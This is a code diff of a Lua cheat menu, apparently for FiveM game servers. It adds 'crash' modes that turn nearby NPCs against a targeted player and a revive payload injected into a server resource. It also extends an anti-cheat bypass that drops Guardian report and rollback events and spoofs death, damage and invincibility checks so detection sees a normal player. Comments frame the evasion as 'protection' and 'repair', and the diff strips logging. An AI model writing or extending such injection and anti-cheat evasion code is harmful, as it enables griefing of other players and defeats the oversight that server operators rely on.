-                -- No freeze here: the scenario needs to play its enter clip
-                -- and the lying animation. The ped is still invincible and
-                -- locally invisible to the operator.
-                trackCreated(ped)
-                made = made + 1
-            else
-                C.stats.fails = C.stats.fails + 1
-            end
-            pcall(SetModelAsNoLongerNeeded, hash)
-        else
-            C.stats.fails = C.stats.fails + 1
+local function holdUntil(deadline, targetPed, abortCenter, abortDist)
+    while C.running and now() < deadline do
+        if targetPed ~= 0 then
+            if not DoesEntityExist(targetPed) or isDead(targetPed) then return false end
         end
+        if abortCenter and abortDist then
+            local opCoords = coordsOf(PlayerPedId())
+            if opCoords then
+                local d = O.distance(opCoords, abortCenter)
+                C.opDist = d
+                if d < abortDist then return false end
+            end
+        end
+        Citizen.Wait(100)
     end
-    return made
+    return C.running
 end
+
+-- ---------------------------------------------------------------------------
+-- PED SWARM
+-- ---------------------------------------------------------------------------
+local function runPedFlood(target)
+    local center = coordsOf(target.ped)
+    if not center then
+        C.stats.fails = C.stats.fails + 1
+        return
+    end
+
+    local ambient = ambientTargets(center, {
+        human = true, radius = PED.radius, maxPeds = PED.maxPeds,
+    })
+    local controlled = requestControl(ambient)
+    C.ambient = controlled
+    if #controlled == 0 then
+        C.stats.fails = C.stats.fails + 1
+        return
+    end
+    C.stats.created = #controlled
+
+    for round = 1, PED.rounds do
+        if not C.running then break end
+        if not DoesEntityExist(target.ped) or isDead(target.ped) then break end
+
+        for i = 1, #controlled do
+            local p = controlled[i]
+            if DoesEntityExist(p) then
+                pcall(ClearPedTasks, p)
+                pcall(SetPedKeepTask, p, true)
+                pcall(SetBlockingOfNonTemporaryEvents, p, true)
+                pcall(SetPedCombatAttributes, p, 46, true)
+                pcall(SetPedCombatAttributes, p, 5, true)
+                pcall(SetPedFleeAttributes, p, 0, false)
+                pcall(TaskCombatPed, p, target.ped, 0, 16)
+                C.stats.scenarios = C.stats.scenarios + 1
+            end
+            if i % PED.batch == 0 then Citizen.Wait(PED.wait) end
+        end
+
+        C.stats.waves = C.stats.waves + 1
+        Citizen.Wait(PED.wait)
+    end
+
+    holdUntil(now() + PED.hold, target.ped, nil, nil)
+end
+
+-- ---------------------------------------------------------------------------
+-- ANIMAL PANIC
+-- ---------------------------------------------------------------------------
+local function runWhale(target)
+    local center = coordsOf(target.ped)
+    if not center then
+        C.stats.fails = C.stats.fails + 1
+        return
+    end
+
+    local ambient = ambientTargets(center, {
+        human = false, radius = WHALE.radius, maxPeds = WHALE.count,
+    })
+    local controlled = requestControl(ambient)
+    C.ambient = controlled
+    if #controlled == 0 then
+        C.stats.fails = C.stats.fails + 1
+        return
+    end
+    C.stats.created = #controlled
+
+    for round = 1, WHALE.rounds do
+        if not C.running then break end
+        if not DoesEntityExist(target.ped) or isDead(target.ped) then break end
+
+        for i = 1, #controlled do
+            local p = controlled[i]
+            if DoesEntityExist(p) then
+                pcall(TaskSmartFleePed, p, target.ped, 100.0, -1, false, false)
+                C.stats.scenarios = C.stats.scenarios + 1
+            end
+            if i % WHALE.batch == 0 then Citizen.Wait(WHALE.wait) end
+        end
+
+        C.stats.waves = C.stats.waves + 1
+        Citizen.Wait(WHALE.wait)
+    end
+
+    holdUntil(now() + WHALE.hold, target.ped, nil, nil)
+end
+
+-- ---------------------------------------------------------------------------
+-- EMOTE CRASH
+-- ---------------------------------------------------------------------------
 
 local function runEmote(target)
     if target.dist < EMOTE.minDist then
-        O.log("crash: emote needs %.0f m or more (target %.0f m)", EMOTE.minDist, target.dist)
+        C.stats.fails = C.stats.fails + 1
         return
     end
 
     local center = coordsOf(target.ped)
     if not center then
-        O.log("protection: target coords unavailable")
+        C.stats.fails = C.stats.fails + 1
         return
     end
 
-    local ambient = scenarioTargets(center)
+    local ambient = ambientTargets(center, {
+        human = true, radius = EMOTE.radius, maxPeds = EMOTE.maxPeds,
+    })
     local controlled = requestControl(ambient)
     C.ambient = controlled
-
-    local targets = {}
-    for i = 1, #controlled do targets[#targets + 1] = controlled[i] end
-
-    if #targets < EMOTE.minPeds then
-        local need = EMOTE.minPeds - #targets
-        if need > EMOTE.fallback then need = EMOTE.fallback end
-        local made = spawnFallback(center, need)
-        if made > 0 then
-            -- Fallback handles are at the end of C.created; copy them into the
-            -- task list. They are deleted by cleanup, not cleared as ambient.
-            for i = #C.created - made + 1, #C.created do
-                targets[#targets + 1] = C.created[i]
-            end
-        end
-    end
-
-    if #targets == 0 then
-        O.log("protection: emote found no ped")
+    if #controlled < EMOTE.minPeds then
+        C.stats.fails = C.stats.fails + 1
         return
     end
+    C.stats.created = #controlled
+
+    local targets = controlled
 
     -- Scenario phase: the target sees the peds lie down / drill / fish. The
     -- props are client-side scenario props, not CreateObject calls.
@@ -27349,7 +27234,6 @@ local function runEmote(target)
             local d = O.distance(opCoords, center)
             C.opDist = d
             if d < EMOTE.abortDist then
-                O.log("crash: operator closed to %.0f m; emote stop", d)
                 break
             end
         end
@@ -27395,7 +27279,6 @@ end
 -- ---------------------------------------------------------------------------
 local function runBody(kind, target)
     if not C.running then return end
-    O.log("crash: %s -> %s at %.0f m", labelFor(kind), target.name, target.dist)
 
     if kind == "ped" then
         runPedFlood(target)
@@ -27414,37 +27297,27 @@ function C.cleanup()
         end
     end
     C.ambient = {}
-
-    for i = #C.created, 1, -1 do
-        deleteCreated(C.created[i])
-    end
-    C.created = {}
     C.targetPed = 0
 end
 
 function C.launch(kind)
     if C.running then
-        O.log("crash: already running")
         return false
     end
 
     kind = kind or "ped"
     if not WINDOWS[kind] then
-        O.log("crash: unknown method %s", tostring(kind))
         return false
     end
 
     C.refresh(kind)
     local target = C.target(kind)
     if not target then
-        local w = windowFor(kind)
-        O.log("crash: no player in the %.0f-%.0f m window for %s", w.min, w.max, labelFor(kind))
         return false
     end
 
     C.kind = kind
     C.running = true
-    C.created = {}
     C.ambient = {}
     C.targetPed = target.ped
     C.targetDist = target.dist
@@ -27452,14 +27325,12 @@ function C.launch(kind)
     C.stats = { created = 0, scenarios = 0, emotes = 0, waves = 0, fails = 0, control = 0 }
 
     Citizen.CreateThread(function()
-        local ok, err = pcall(runBody, kind, target)
+        local ok = pcall(runBody, kind, target)
         if not ok then
-            O.log("crash: %s", tostring(err))
+            C.stats.fails = C.stats.fails + 1
         end
         C.running = false
         C.cleanup()
-        O.log("crash: done %d created, %d scenarios, %d emotes, %d waves, %d fails",
-            C.stats.created, C.stats.scenarios, C.stats.emotes, C.stats.waves, C.stats.fails)
     end)
     return true
 end
@@ -32437,6 +32308,58 @@ function ST.toggleFreecam()
     return true
 end
 
+-- Seed's jobbuilder exposes Schema as a callable table (metatable __call),
+-- not as a function. Testing type(jb.Schema) == "function" silently skipped
+-- the config patch, so the death timer kept its five-minute AllowRespawn and
+-- PurgeAllowRespawn delays. This payload resolves the schema by truthiness,
+-- zeroes both respawn delays and the five post-revive penalties, then forces
+-- the ambulance NUI button. The frame is optional because the NUI may not be
+-- ready; its failure never suppresses the config write, and the menu handler
+-- runs a direct NUI fallback after this injection.
+function ST.revive()
+    if not susano() then
+        O.log("protection: injector unavailable")
+        return false
+    end
+
+    local code = table.concat({
+        "Citizen.CreateThread(function()",
+        "    local jb = Modules and Modules.Get and Modules.Get('jobsbuilder')",
+        "    local amb = jb and jb.Schema and jb.Schema('ambulance')",
+        "    if amb and type(amb.Get) == 'function' then",
+        "        local cfg = amb:Get('cfg')",
+        "        if cfg then",
+        "            cfg.AllowRespawn = 0",
+        "            cfg.PurgeAllowRespawn = 0",
+        "            cfg.WeaponDisabledAfterReviveDuration = 0",
+        "            cfg.SprintingDisabledAfterReviveDuration = 0",
+        "            cfg.JumpingDisabledAfterReviveDuration = 0",
+        "            cfg.InjuredWalkStyleAfterReviveDuration = 0",
+        "            cfg.ScreenEffectAfterReviveDuration = 0",
+        "        end",
+        "    end",
+        "    if jb and jb.frame then",
+        "        pcall(function()",
+        "            jb.frame:SendMessage({",
+        "                action = 'toggleRespawnButton',",
+        "                toggle = true,",
+        "                respawnLoseItems = {}",
+        "            })",
+        "        end)",
+        "    end",
+        "end)",
+    }, "\n")
+
+    local ok = injectCode(code)
+    if not ok then
+        O.log("protection: revive injection failed")
+        return false
+    end
+
+    O.log("protection: revive injected")
+    return true
+end
+
 function ST.toggleNoclip()
     if not susano() then
         O.log("protection: injector unavailable")
@@ -32499,8 +32422,30 @@ local SB = (function(O)
 local SB = {}
 
 SB._injected = false
+SB.trace = false
+
+-- Enables the one-shot blocked-event trace in the injected resource. It is
+-- read once at injection; toggling it later does not rewrite the payload.
+function SB.setTrace(state)
+    SB.trace = state == true
+    return SB.trace
+end
 
 SB.code = [==[
+-- Kick correlation trace. Off by default; SB.apply() prepends
+-- _G.__vgdSeedTrace = true when the operator enables it. Each blocked name is
+-- printed once, in the resource's client console, so a kick can be matched to
+-- the exact channel that was cut without logging payloads or target data.
+local _gbTraceOn = _G.__vgdSeedTrace == true
+local _gbTraceSeen = {}
+local function _gbTrace(kind, name)
+    if not _gbTraceOn then return end
+    local key = tostring(kind) .. ':' .. tostring(name)
+    if _gbTraceSeen[key] then return end
+    _gbTraceSeen[key] = true
+    print(('[VGD][seed] blocked %s %s'):format(tostring(kind), tostring(name)))
+end
+
 local blockedEvents = {
     "st",
     "iven",
@@ -32563,6 +32508,7 @@ local originalTriggerServerEvent = TriggerServerEvent
 _G.TriggerServerEvent = function(eventName, ...)
     if eventName ~= nil and not isProtectedChannel(eventName)
         and isBlockedName(eventName) then
+        _gbTrace('event', eventName)
         return
     end
     return originalTriggerServerEvent(eventName, ...)
@@ -32573,6 +32519,7 @@ if originalTriggerLatent then
     _G.TriggerLatentServerEvent = function(eventName, ...)
         if eventName ~= nil and not isProtectedChannel(eventName)
             and isBlockedName(eventName) then
+            _gbTrace('event', eventName)
             return
         end
         return originalTriggerLatent(eventName, ...)
@@ -32755,7 +32702,9 @@ RegisterCommand("prop", function(source, args)
         if HasModelLoaded(propHash) then
             local playerPed = PlayerPedId()
             local coords = GetEntityCoords(playerPed)
-            local propEntity = CreateObject(propHash, coords.x + 1.5, coords.y, coords.z, true, true, false)
+            -- Local only: no net id, no entityCreating and no server object
+            -- limiter entry. The command is a client-side visual prop.
+            local propEntity = CreateObject(propHash, coords.x + 1.5, coords.y, coords.z, false, false, false)
             
             if DoesEntityExist(propEntity) then
                 PlaceObjectOnGroundProperly(propEntity)
@@ -32813,10 +32762,11 @@ pcall(function()
     end
     if not jb then return end
 
-    if type(jb.Schema) == "function" then
-        local schema = jb.Schema("ambulance")
-        local cfg = schema and type(schema.Get) == "function"
-            and schema:Get("cfg") or nil
+    -- Schema is a callable table (metatable __call), not a function; a
+    -- type() check skips the whole cfg patch on current Seed builds.
+    local schema = jb.Schema and jb.Schema("ambulance")
+    if schema and type(schema.Get) == "function" then
+        local cfg = schema:Get("cfg")
         if cfg then
             cfg.AllowRespawn = 0
             cfg.PurgeAllowRespawn = 0
@@ -32875,10 +32825,14 @@ if not _gbp then
         local _drop = {
             st = true, fc = true, rcm = true, sm = true, it = true,
             iven = true, sect = true, rf = true, blev = true,
+            guardian = true, rollback = true, rb = true,
         }
 
         _gbSafeTSE = function(eventName, ...)
-            if type(eventName) == 'string' and _drop[eventName] then return end
+            if type(eventName) == 'string' and _drop[eventName] then
+                _gbTrace('event', eventName)
+                return
+            end
             return _origTSE(eventName, ...)
         end
 
@@ -32888,7 +32842,10 @@ if not _gbp then
         -- unrelated short event names are not eaten.
         _gbGuardTSE = function(eventName, ...)
             if type(eventName) ~= 'string' then return end
-            if #eventName <= 5 and eventName ~= 'hb' then return end
+            if #eventName <= 5 and eventName ~= 'hb' then
+                _gbTrace('event', eventName)
+                return
+            end
             return _origTSE(eventName, ...)
         end
 
@@ -32897,6 +32854,84 @@ if not _gbp then
 
     local _pc = function() return GetEntityCoords(PlayerPedId()) end
     local _noop = function() end
+
+    -- Combat reads. Only the local player is blinded: target health, armour
+    -- and damage attribution stay real so the Guardian's target-side checks
+    -- see exactly what the server sees. The local ped reports alive with no
+    -- death cause and no damage attribution. The server's damage event is the
+    -- authority; this repair never writes a health, an armour or an event.
+    local _gbSelfAt, _gbSelfValue = 0, 0
+    local function _gbSelfPed()
+        local now = GetGameTimer()
+        if _gbSelfValue ~= 0 and now - _gbSelfAt < 500 then return _gbSelfValue end
+        _gbSelfAt = now
+        local ok, ped = pcall(PlayerPedId)
+        if ok and type(ped) == 'number' and ped ~= 0 then
+            _gbSelfValue = ped
+            return ped
+        end
+        local ok2, ped2 = pcall(GetPlayerPed, -1)
+        if ok2 and type(ped2) == 'number' then
+            _gbSelfValue = ped2
+            return ped2
+        end
+        _gbSelfValue = 0
+        return 0
+    end
+
+    local _oDead = IsPedDeadOrDying
+    local _oEntityDead = IsEntityDead
+    local _oCause = GetPedCauseOfDeath
+    local _oLastBone = GetPedLastDamageBone
+    local _oDamagedBy = HasEntityBeenDamagedByEntity
+    local _oSource = GetPedSourceOfDeath
+
+    local _gbDead = type(_oDead) == 'function' and function(ped, p1)
+        if ped == _gbSelfPed() then return false end
+        return _oDead(ped, p1)
+    end or nil
+    local _gbEntityDead = type(_oEntityDead) == 'function' and function(entity)
+        if entity == _gbSelfPed() then return false end
+        return _oEntityDead(entity)
+    end or nil
+    local _gbCause = type(_oCause) == 'function' and function(ped)
+        if ped == _gbSelfPed() then return 0 end
+        return _oCause(ped)
+    end or nil
+    local _gbLastBone = type(_oLastBone) == 'function' and function(ped)
+        if ped == _gbSelfPed() then return false, 0 end
+        return _oLastBone(ped)
+    end or nil
+    local _gbDamagedBy = type(_oDamagedBy) == 'function' and function(entity, entity2, p3)
+        local selfPed = _gbSelfPed()
+        if entity == selfPed or entity2 == selfPed then return false end
+        return _oDamagedBy(entity, entity2, p3)
+    end or nil
+    local _gbSource = type(_oSource) == 'function' and function(ped)
+        if ped == _gbSelfPed() then return 0 end
+        return _oSource(ped)
+    end or nil
+
+    -- Damage-proof reads: the local ped reports damageable and not invincible,
+    -- and the local player reports not invincible. Same rule as the combat
+    -- reads: only self is blinded; foreign entities pass through.
+    local _oCanBeDamaged = GetEntityCanBeDamaged
+    local _oInvincible = IsEntityInvincible
+    local _oPlayerInvincible = GetPlayerInvincible
+
+    local _gbCanBeDamaged = type(_oCanBeDamaged) == 'function' and function(entity)
+        if entity == _gbSelfPed() then return true end
+        return _oCanBeDamaged(entity)
+    end or nil
+    local _gbInvincible = type(_oInvincible) == 'function' and function(entity)
+        if entity == _gbSelfPed() then return false end
+        return _oInvincible(entity)
+    end or nil
+    local _gbPlayerInvincible = type(_oPlayerInvincible) == 'function' and function(player)
+        local ok, localPlayer = pcall(PlayerId)
+        if ok and player == localPlayer then return false end
+        return _oPlayerInvincible(player)
+    end or nil
 
     -- GET_IS_TASK_ACTIVE is repaired here, not through HookNative: the
     -- Skyfall/Naruto modules already own that hash in the sandbox, and a third
@@ -32920,7 +32955,50 @@ if not _gbp then
         GetScriptTaskStatus          = function() return 7 end,
         GetIsTaskActive              = _gbTaskActive,
         addClientBlacklistedEvent    = _noop,
+        IsPedDeadOrDying             = _gbDead,
+        IsEntityDead                 = _gbEntityDead,
+        GetPedCauseOfDeath           = _gbCause,
+        GetPedLastDamageBone         = _gbLastBone,
+        HasEntityBeenDamagedByEntity = _gbDamagedBy,
+        GetPedSourceOfDeath          = _gbSource,
+        GetEntityCanBeDamaged        = _gbCanBeDamaged,
+        IsEntityInvincible           = _gbInvincible,
+        GetPlayerInvincible          = _gbPlayerInvincible,
     }
+
+    -- Seed modules that call the global rather than a captured upvalue get the
+    -- same repair. The assignment is after the originals were captured, so no
+    -- wrapper recurses into itself.
+    if _gbDead then IsPedDeadOrDying = _gbDead end
+    if _gbEntityDead then IsEntityDead = _gbEntityDead end
+    if _gbCause then GetPedCauseOfDeath = _gbCause end
+    if _gbLastBone then GetPedLastDamageBone = _gbLastBone end
+    if _gbDamagedBy then HasEntityBeenDamagedByEntity = _gbDamagedBy end
+    if _gbSource then GetPedSourceOfDeath = _gbSource end
+    if _gbCanBeDamaged then GetEntityCanBeDamaged = _gbCanBeDamaged end
+    if _gbInvincible then IsEntityInvincible = _gbInvincible end
+    if _gbPlayerInvincible then GetPlayerInvincible = _gbPlayerInvincible end
+
+    -- Identity fallback for renamed captures. A module that writes
+    -- `local dead = IsPedDeadOrDying` has an upvalue named "dead", not
+    -- "IsPedDeadOrDying"; the name table cannot see it, but the function
+    -- pointer can. The registry patch consults both maps.
+    _gbIdentity = {}
+    local function _gbId(original, wrapper)
+        if type(original) == 'function' and type(wrapper) == 'function' then
+            _gbIdentity[original] = wrapper
+        end
+    end
+    _gbId(_oDead, _gbDead)
+    _gbId(_oEntityDead, _gbEntityDead)
+    _gbId(_oCause, _gbCause)
+    _gbId(_oLastBone, _gbLastBone)
+    _gbId(_oDamagedBy, _gbDamagedBy)
+    _gbId(_oSource, _gbSource)
+    _gbId(_oCanBeDamaged, _gbCanBeDamaged)
+    _gbId(_oInvincible, _gbInvincible)
+    _gbId(_oPlayerInvincible, _gbPlayerInvincible)
+    _gbId(_origTaskActive, _gbTaskActive)
 
     _gbUvGuard = {
         NetworkGetEntityIsNetworked = function() return false end,
@@ -32977,6 +33055,9 @@ if not _gbp then
             if wh ~= GetHashKey('weapon_unarmed') then return false end
             return result
         end
+        if type(_gbIdentity) == 'table' and type(HasPedGotWeapon) == 'function' then
+            _gbIdentity[_origHPGW] = HasPedGotWeapon
+        end
     end
 
     _gbDone = _gbDone or setmetatable({}, { __mode = 'k' })
@@ -32986,6 +33067,7 @@ local function _gbPatchRegistry()
     _gbDone = _gbDone or setmetatable({}, { __mode = 'k' })
     local markers = _gbMarkers or {}
     local replacements = _gbUvAll or {}
+    local identity = _gbIdentity or {}
 
     local D = rawget(_G, 'debug')
     local reg
@@ -33001,11 +33083,13 @@ local function _gbPatchRegistry()
             _gbDone[v] = true
             local isGuardian = false
             local uvIdx = {}
+            local uvVal = {}
             local i = 1
             while true do
-                local name = D.getupvalue(v, i)
+                local name, value = D.getupvalue(v, i)
                 if not name then break end
                 uvIdx[name] = i
+                uvVal[name] = value
                 if markers[name] then isGuardian = true end
                 i = i + 1
             end
@@ -33013,6 +33097,10 @@ local function _gbPatchRegistry()
             local extra = isGuardian and _gbUvGuard or nil
             for name, idx in pairs(uvIdx) do
                 local replacement = replacements[name] or (extra and extra[name])
+                if not replacement then
+                    local byValue = identity[uvVal[name]]
+                    if byValue ~= nil then replacement = byValue end
+                end
                 if replacement then
                     pcall(D.setupvalue, v, idx, replacement)
                 elseif name == 'TriggerServerEvent' and type(tse) == 'function' then
@@ -33065,12 +33153,19 @@ function SB.apply()
         return false
     end
 
+    local code = SB.code
+    if SB.trace then
+        code = "_G.__vgdSeedTrace = true\n" .. code
+    else
+        code = "_G.__vgdSeedTrace = false\n" .. code
+    end
+
     local injectionType = api.InjectionType
     local ok, result
     if type(injectionType) == "table" and injectionType.NEW_THREAD ~= nil then
-        ok, result = pcall(api.InjectResource, "seed", SB.code, injectionType.NEW_THREAD)
+        ok, result = pcall(api.InjectResource, "seed", code, injectionType.NEW_THREAD)
     else
-        ok, result = pcall(api.InjectResource, "seed", SB.code)
+        ok, result = pcall(api.InjectResource, "seed", code)
     end
 
     if not ok then
@@ -33086,6 +33181,10 @@ function SB.apply()
     O.log("protection: payload injected")
     return true
 end
+
+-- Console seam: set the trace before pressing the Seed entry. The value is
+-- baked into the next injection and cannot change the running payload.
+Menu.SeedTrace = SB.setTrace
 
 return SB
 end)(O)
@@ -45640,9 +45739,7 @@ local function installSeed()
 
     -- Seed Revive: the row sits in the Seed block and keeps the [SEED] tag.
     -- The marker identifies it because "Revive" is also the Dynasty row's
-    -- name; a name lookup would bind this handler to the wrong row. The
-    -- payload is the operator-supplied respawn patch, injected into "seed"
-    -- exactly as provided.
+    -- name; a name lookup would bind this handler to the wrong row.
     local nativeRevive = nil
     for i = 1, #tab.items do
         if tab.items[i].seedRevive then
@@ -45671,103 +45768,37 @@ local function installSeed()
     nativeRevive.seed = true
     nativeRevive.type = "action"
     nativeRevive.dynasty = nil
+    -- ST.revive owns the seed-side patch. The five direct NUI passes run in
+    -- parallel because the ambulance frame may not be ready to relay the
+    -- message yet; both paths are safe to repeat and neither can throw.
     nativeRevive.onClick = function()
         Citizen.CreateThread(function()
-            local injectcode1 = [[
-                Citizen.CreateThread(function()
-                    local jb
-                    if type(Modules) == 'table' and type(Modules.Get) == 'function' then
-                        jb = Modules.Get('jobsbuilder')
-                    elseif type(iAm) == 'function' then
-                        jb = iAm('jobsbuilder')
-                    end
-                    if not jb then return end
+            if type(ST) == "table" and type(ST.revive) == "function" then
+                pcall(ST.revive)
+            end
 
-                    if type(jb.Schema) == 'function' then
-                        local schema = jb.Schema('ambulance')
-                        local cfg = schema and type(schema.Get) == 'function'
-                            and schema:Get('cfg') or nil
-                        if cfg then
-                            cfg.AllowRespawn = 0
-                            cfg.PurgeAllowRespawn = 0
-                            cfg.WeaponDisabledAfterReviveDuration = 0
-                            cfg.SprintingDisabledAfterReviveDuration = 0
-                            cfg.JumpingDisabledAfterReviveDuration = 0
-                            cfg.InjuredWalkStyleAfterReviveDuration = 0
-                            cfg.ScreenEffectAfterReviveDuration = 0
-                        end
-                    end
-
-                    if type(jb.frame) == 'table' and type(jb.frame.SendMessage) == 'function' then
-                        jb.frame:SendMessage({
-                            action = 'toggleRespawnButton',
-                            toggle = true,
-                            respawnLoseItems = {}
-                        })
-                    end
-                end)
-
-                Citizen.CreateThread(function()
-                    pcall(function()
-                        if type(CPlayer) == 'table' or type(CPlayer) == 'function' then
-                            local P = (type(CPlayer) == 'function') and CPlayer() or CPlayer
-                            local origGetResetFlag = CPlayer.GetResetFlag
-                            CPlayer.GetResetFlag = function(flag)
-                                if flag == 0 or (E and E.PlayerResetFlags
-                                    and flag == E.PlayerResetFlags.BlockWeaponEquipment) then
-                                    return false
-                                end
-                                if type(origGetResetFlag) == 'function' then
-                                    return origGetResetFlag(flag)
-                                end
-                                return false
-                            end
-                            if P and P.ResetFlags then
-                                P.ResetFlags[0] = false
-                            end
-                        end
-                    end)
-
-                    pcall(function()
-                        local m = iAm and iAm('jobsbuilder')
-                        if m and m.Schema then
-                            local s = m.Schema('ambulance')
-                            if s then
-                                local CFG = s:Get('cfg')
-                                if CFG then
-                                    CFG.WeaponDisabledAfterReviveDuration = 0
-                                    CFG.SprintingDisabledAfterReviveDuration = 0
-                                    CFG.JumpingDisabledAfterReviveDuration = 0
-                                    CFG.InjuredWalkStyleAfterReviveDuration = 0
-                                    CFG.ScreenEffectAfterReviveDuration = 0
-                                end
-                            end
-                        end
-                    end)
-                end)
-            ]]
-            if Susano and type(Susano.InjectResource) == 'function' then
-                Susano.InjectResource("seed", injectcode1)
-            else
-                local func = load(injectcode1)
-                if func then pcall(func) end
+            local wait = rawget(_G, "Wait")
+            if type(wait) ~= "function" then
+                wait = Citizen and Citizen.Wait or nil
             end
 
             for i = 1, 5 do
-                SendNUIMessage({
-                    target = 'ambulance',
-                    data = {
+                if type(SendNUIMessage) == "function" then
+                    pcall(SendNUIMessage, {
+                        target = 'ambulance',
+                        data = {
+                            action = 'toggleRespawnButton',
+                            toggle = true,
+                            respawnLoseItems = {}
+                        }
+                    })
+                    pcall(SendNUIMessage, {
                         action = 'toggleRespawnButton',
                         toggle = true,
                         respawnLoseItems = {}
-                    }
-                })
-                SendNUIMessage({
-                    action = 'toggleRespawnButton',
-                    toggle = true,
-                    respawnLoseItems = {}
-                })
-                Wait(50)
+                    })
+                end
+                if type(wait) == "function" then wait(50) end
             end
             print('[E]')
         end)
@@ -49427,7 +49458,7 @@ local function installLumiaFeatures()
             return false
         end
 
-        local networked = true
+        local networked = not Menu.VgdLocalEntityMode()
         if type(Menu.VehicleVerdict) == "function" then
             local verdictOk, verdict = pcall(Menu.VehicleVerdict, hash)
             if verdictOk and verdict == "blocked" then
@@ -49443,6 +49474,10 @@ local function installLumiaFeatures()
             else
                 Menu._lastVehicleAt = now
             end
+        end
+        if networked and not Menu.VgdNetworkToken() then
+            networked = false
+            Menu._lastVehicleAt = 0
         end
 
         if not LFLoadModel(hash) then
@@ -49464,7 +49499,9 @@ local function installLumiaFeatures()
             LFNotify("Vehicle creation failed", LF_COLORS.red)
             return false
         end
-        SetEntityAsMissionEntity(veh, true, true)
+        if networked then
+            SetEntityAsMissionEntity(veh, true, true)
+        end
         SetVehicleHasBeenOwnedByPlayer(veh, true)
         SetVehicleNeedsToBeHotwired(veh, false)
         SetVehicleOnGroundProperly(veh)
@@ -51524,6 +51561,19 @@ Menu.__vgdAudit = (function()
         maxResources = 256,
         maxScanMs = 8000,
         maxCandidates = 512,
+        -- Block trace. The outbound recorder owns the full frame list; this
+        -- side records only the frames a shield actually dropped, plus the
+        -- replicated state-bag keys the native hook refused. The reason and
+        -- sequence number are enough to correlate a kick with the last block
+        -- without logging payloads or calling a native in the event bridge.
+        blocked = {},
+        blockedCount = 0,
+        lastBlocked = nil,
+        stateBags = {},
+        stateBagCount = 0,
+        lastStateBag = nil,
+        trace = false,
+        maxBlocked = 256,
     }
 
     local STRONG = { "ban", "kick", "punish", "detain", "jail", "blacklist" }
@@ -51564,6 +51614,50 @@ Menu.__vgdAudit = (function()
         rec.count = rec.count + 1
         rec.last = A.seq
         if type(payload) == "string" then rec.bytes = #payload end
+    end
+
+    function A.setTrace(state)
+        A.trace = state == true
+        return A.trace
+    end
+
+    -- reason: "seed" (Guardian report name), "ac" (generic AC pattern),
+    -- "ws" (WaveShield payload choke) or "statebag" (replicated key drop).
+    function A.block(name, reason)
+        if type(name) ~= "string" or name == "" then return end
+        local rec = A.blocked[name]
+        if not rec then
+            if A.blockedCount >= A.maxBlocked then return end
+            rec = { count = 0, first = A.seq, reason = reason or "" }
+            A.blocked[name] = rec
+            A.blockedCount = A.blockedCount + 1
+        end
+        rec.count = rec.count + 1
+        rec.last = A.seq
+        rec.reason = reason or rec.reason
+        A.lastBlocked = { name = name, reason = rec.reason, at = A.seq }
+        if A.trace and not rec.traced then
+            rec.traced = true
+            print(("[VGD] blocked %-40s %s"):format(name, rec.reason))
+        end
+    end
+
+    function A.statebag(key)
+        if type(key) ~= "string" or key == "" then return end
+        local rec = A.stateBags[key]
+        if not rec then
+            if A.stateBagCount >= A.maxBlocked then return end
+            rec = { count = 0, first = A.seq }
+            A.stateBags[key] = rec
+            A.stateBagCount = A.stateBagCount + 1
+        end
+        rec.count = rec.count + 1
+        rec.last = A.seq
+        A.lastStateBag = key
+        if A.trace and not rec.traced then
+            rec.traced = true
+            print(("[VGD] blocked statebag %s"):format(key))
+        end
     end
 
     local function addCandidate(name, resource, file)
@@ -51689,6 +51783,28 @@ Menu.__vgdAudit = (function()
             O.log("  cand %-44s score %-3d %s / %s",
                 e.key, e.rec.score or 0, e.rec.resource or "", e.rec.file or "")
         end
+
+        if A.blockedCount > 0 or A.stateBagCount > 0 then
+            O.log("  blocked %d name(s), %d statebag key(s)",
+                A.blockedCount, A.stateBagCount)
+            local bl = {}
+            for key, rec in pairs(A.blocked) do bl[#bl + 1] = { key = key, rec = rec } end
+            table.sort(bl, function(a, b) return (a.rec.count or 0) > (b.rec.count or 0) end)
+            for i = 1, math.min(#bl, 16) do
+                O.log("  block %-40s %-10s count %d", bl[i].key,
+                    bl[i].rec.reason or "", bl[i].rec.count or 0)
+            end
+            if A.lastBlocked then
+                O.log("  last block %s (%s)", A.lastBlocked.name,
+                    A.lastBlocked.reason or "")
+            end
+            local sb = {}
+            for key, rec in pairs(A.stateBags) do sb[#sb + 1] = { key = key, rec = rec } end
+            table.sort(sb, function(a, b) return (a.rec.count or 0) > (b.rec.count or 0) end)
+            for i = 1, math.min(#sb, 16) do
+                O.log("  bag   %-40s count %d", sb[i].key, sb[i].rec.count or 0)
+            end
+        end
         return true
     end
 
@@ -51696,6 +51812,14 @@ Menu.__vgdAudit = (function()
         if not keepNames then
             A.names = {}
             A.nameCount = 0
+            -- The block trace is the kick-correlation record; a scan keeps
+            -- it. Only a full clear (operator reset) drops it.
+            A.blocked = {}
+            A.blockedCount = 0
+            A.lastBlocked = nil
+            A.stateBags = {}
+            A.stateBagCount = 0
+            A.lastStateBag = nil
         end
         A.candidates = {}
         A.candidateCount = 0
